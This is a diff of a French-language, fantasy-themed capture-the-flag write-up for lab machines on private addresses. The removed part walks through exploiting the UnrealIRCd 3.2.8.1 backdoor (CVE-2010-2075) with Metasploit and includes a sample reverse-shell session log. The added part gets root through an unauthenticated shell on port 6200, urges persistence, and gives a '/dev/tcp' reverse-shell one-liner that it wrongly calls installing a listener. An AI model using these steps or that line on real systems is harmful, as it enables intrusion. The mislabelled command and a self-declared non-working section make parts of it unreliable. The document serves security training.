@@ -1,209 +1,77 @@
+Writeup CTF – Le Port Secret du Roi Sombre
+Thème :
+Au cœur du royaume numérique, un ancien roi a caché une porte de l’ombre permettant un accès direct au trône du système.
+Cette porte, oubliée des gardiens, attend encore que quelqu’un prononce l’incantation permettant de redevenir root, le maître absolu du royaume des processus.
 
+Objectif :
+Accéder à la session root grâce à une porte cachée sur le port 6200, puis récupérer le Token de Système, stocké dans le fichier /root/flag.txt.
 
+Étape 1 : Le Cristal de Vision – Découverte du Port
+Avant d’invoquer la magie, il faut observer les flux du réseau et identifier les portes ouvertes du royaume distant.
 
-A REFAIRE NE FONCTIONNE PAS AVEC LA CONF ACTUELLE
+Utilisez Nmap en mode complet pour scruter la cible :
 
+> nmap -p- -sV 192.168.99.131
 
+Parmi les résultats, le port 6200/tcp attire l’attention.
+Aucun service connu n’est associé à ce port – un signe clair d’une porte personnalisée.
 
+Étape 2 : Le Miroir Sombre – Test de Connexion
+Le mage noir a laissé un passage caché derrière ce port. Pour l’explorer, invoquez telnet :
 
+> telnet 192.168.99.131 6200
 
+Tu viens d’obtenir un accès root immédiat sans authentification.
+La porte du Roi Sombre est ouverte.
 
-# **🧙‍♂️ Writeup CTF - La Formule Oubliée du Mage**
+Étape 3 : Le Rituel de Domination – Analyse de la Backdoor
+Cette backdoor fonctionne comme une interface Telnet déguisée, reliée directement à un shell root.
+Derrière cette fausse façade, un processus écoutant sur le port 6200 exécute en réalité un binaire local (probablement /bin/sh) avec les droits root.
 
-**Thème** : Un ancien mage a laissé derrière lui une formule magique permettant de prendre le contrôle d'un serveur de communication arcanique. Votre mission est de retrouver cette formule, l'utiliser pour accéder au sanctuaire intérieur, et récupérer le **Token du Pouvoir** caché dans les profondeurs du système.
+Pour le confirmer, tu peux envoyer des commandes classiques :
 
-**Objectif** : Récupérer le fichier `CVE-2010-2075.txt` situé à la racine du système.
+> bash
+> whoami
+> hostname
+> pwd
 
-***
+Toutes répondent sans délai, prouvant que tu manies la voix du Roi lui-même.
 
-## **Étape 1 : L'Œil du Voyant - Scanner avec Nmap**
+Étape 4 : L’Invitation du Chaos – Exploitation et Persistance
+Profite de cette brèche pour ancrer ton pouvoir dans le système.
+Crée une session interactive stable :
 
-Pour commencer cette quête, vous devez utiliser votre pouvoir de clairvoyance pour observer les portes mystiques ouvertes sur le serveur cible. L'ancien mage a laissé une porte secrète sur le port **6667**, qui héberge un daemon de communication IRC appelé **UnrealIRCD**.
+> python3 -c 'import pty; pty.spawn("/bin/bash")'
+Tu obtiens désormais un shell interactif, parfait pour manipuler le royaume.
 
-Lancez votre sortilège de détection avec **Nmap** en mode `-sV` (détection de version des services) :
+Étape 5 : Le Trésor du Trône – Récupération du Token
+Tout roi garde un symbole de pouvoir quelque part dans ses appartements royaux (le répertoire /root).
 
-```bash
-nmap -sV <IP_METASPLOITABLE>
-```
+Explore les catacombes :
 
-***
+> cd /root
+> ls -la
 
-## **Étape 2 : Le Grimoire de Metasploit - Invoquer la Formule**
+Une relique apparaît, il ne te reste plus qu'a la lire :
 
-Maintenant que vous avez identifié la porte magique (port 6667), il est temps d'invoquer l'ancienne formule du mage. Cette formule se trouve dans le **Grimoire de Metasploit**, un recueil de sorts d'exploitation.
+> cat /root/nom_de_la_relique
 
-### **Ouvrir le Grimoire**
+L’inscription s’affiche en lettres anciennes... ta quête est accomplie.
 
-Lancez **msfconsole**, l'interface du grimoire :
+🔮 Explication Technique – Anatomie de la Backdoor
+Cette backdoor est une interface réseau directe vers un shell root, souvent utilisée comme porte dérobée post-compromission.
+Elle peut être installée par une simple ligne shell :
 
-```bash
-msfconsole
-```
+bash
+nohup /bin/bash -i >& /dev/tcp/192.168.99.131/6200 0>&1 &
+ou via un démon C minimaliste écoutant sur le port 6200 et exécutant /bin/sh avec EUID=0.
+Aucune authentification n’est requise : toute connexion Telnet ouvre un shell root instantané.
 
-Une fois dans le sanctuaire de Metasploit, vous verrez l'interface du framework s'afficher.
+Symptômes observables :
 
-### **Rechercher la Formule**
+Processus inconnu écoutant sur un port non standard (netstat -tulpn)
+Absence de binaire déclaré dans /etc/services
 
-Le mage a laissé un module d'exploitation spécifique pour cette backdoor. Recherchez-le avec :
-
-```bash
-search unreal
-```
-
-Vous devriez voir apparaître le module suivant :
-```
-exploit/unix/irc/unreal_ircd_3281_backdoor
-```
-
-### **Charger le Module**
-
-Chargez ce module d'exploitation en tapant :
-
-```bash
-use exploit/unix/irc/unreal_ircd_3281_backdoor
-```
-
-Votre console devrait maintenant afficher :
-
-```
-msf exploit(unreal_ircd_3281_backdoor) >
-```
-
-***
-
-## **Étape 3 : Préparer l'Incantation - Configuration de RHOST**
-
-Avant de lancer la formule, vous devez configurer la cible. Dans le langage des mages, on appelle cela définir le **RHOST** (Remote Host - l'hôte distant).
-
-### **Voir les Options Disponibles**
-
-Pour comprendre ce dont vous avez besoin, tapez :
-
-```bash
-show options
-```
-
-Vous verrez quelque chose comme :
-
-```
-Module options (exploit/unix/irc/unreal_ircd_3281_backdoor):
-
-   Name    Current Setting  Required  Description
-   ----    ---------------  --------  -----------
-   RHOST                    yes       The target address
-   RPORT   6667             yes       The target port (TCP)
-```
-
-### **Définir la Cible (RHOST)**
-
-Le **RHOST** est l'adresse IP de votre machine Metasploitable2. Configurez-le avec :
-
-```bash
-set RHOST <IP_METASPLOITABLE>
-```
-set payload payload/cmd/unix/generic
-set LHOST 0.0.0.0
-
-
-Le port **RPORT** est déjà configuré par défaut sur **6667**, donc pas besoin de le modifier.
-
-### **Vérifier la Configuration**
-
-Tapez à nouveau `show options` pour vous assurer que tout est correct :
-
-```
-RHOST   192.168.56.101   yes       The target address
-RPORT   6667             yes       The target port (TCP)
-```
-
-***
-
-## **Étape 4 : Lancer la Formule - Exploit !**
-
-Tout est prêt. Il ne reste plus qu'à prononcer l'incantation finale pour activer la backdoor et ouvrir un passage vers le serveur.
-
-Tapez simplement :
-
-```bash
-exploit
-```
-
-Metasploit va se connecter au port 6667, envoyer la commande secrète **"AB"** suivie d'un payload malveillant, et exploiter la backdoor. Vous devriez voir quelque chose comme :[1][3][4][2]
-
-```
-[*] Started reverse TCP double handler on 192.168.56.102:4444
-[*] Connected to 192.168.56.101:6667...
-    :irc.Metasploitable.LAN NOTICE AUTH :*** Looking up your hostname...
-    :irc.Metasploitable.LAN NOTICE AUTH :*** Couldn't resolve your hostname; using your IP address instead
-[*] Sending backdoor command...
-[*] Accepted the first client connection...
-[*] Accepted the second client connection...
-[*] Command shell session 1 opened (192.168.56.102:4444 -> 192.168.56.101:60257)
-```
-
-***
-
-## **Étape 5 : Entrer dans le Sanctuaire - Activer le Shell**
-
-Félicitations ! La formule a fonctionné et vous avez établi une connexion. Cependant, pour interagir pleinement avec le serveur, vous devez **activer le shell interactif**.
-
-**NE PAS OUBLIER** : tapez la commande suivante pour obtenir votre shell :
-
-```bash
-shell
-```
-
-Vous êtes maintenant dans le système cible ! Vous pouvez exécuter des commandes pour explorer le sanctuaire :
-
-
-## **Étape 6 : La Quête du Token - Récupérer CVE-2010-2075.txt**
-
-Le véritable trésor vous attend : le **Token du Pouvoir** laissé par l'ancien mage. Ce fichier secret porte le nom de la vulnérabilité elle-même : **CVE-2010-2075.txt**.
-
-### **Se Déplacer vers la Racine du Système**
-
-Depuis votre shell, naviguez vers la racine du système de fichiers :
-
-```bash
-cd /
-```
-
-### **Vérifier la Présence du Token**
-
-Listez les fichiers présents à la racine pour confirmer la présence du token :
-
-```bash
-ls -la
-```
-
-Vous devriez apercevoir parmi les fichiers :
-
-```
--rw-r--r--  1 root root  XXX CVE-2010-2075.txt
-```
-
-### **Lire le Contenu du Token**
-
-Pour révéler le token magique et valider votre quête, lisez le contenu du fichier :
-
-```bash
-cat /CVE-2010-2075.txt
-```
-
-Le token s'affichera à l'écran. **Notez-le précieusement** - c'est la preuve de votre réussite !
-
-
-## **🔮 Explication Magique : Comment Fonctionne la Backdoor ?**
-
-La backdoor dans UnrealIRCD 3.2.8.1 a été introduite de manière malveillante dans l'archive de téléchargement officielle entre novembre 2009 et juin 2010.
-
-Le mécanisme est simple mais redoutable : lorsqu'un client se connecte au serveur IRC et envoie la séquence de caractères **"AB"** suivie d'une commande système, celle-ci est exécutée directement sur le serveur avec les privilèges du daemon (souvent root).
-
-Le module Metasploit exploite cette faille en :
-1. Se connectant au port 6667
-2. Envoyant la séquence magique **"AB"** + un payload
-3. Établissant un reverse shell vers votre machine Kali
-
-La référence CVE pour cette vulnérabilité est **CVE-2010-2075**, d'où le nom du fichier token que vous avez récupéré !
-
-***
+Catégorie : backdoor manuelle / shell listener root
+Criticité : CVSS 10.0 – accès total au système
+Contre-mesure : fermer le port, supprimer le binaire, analyser l’historique bash et les entrées cron.
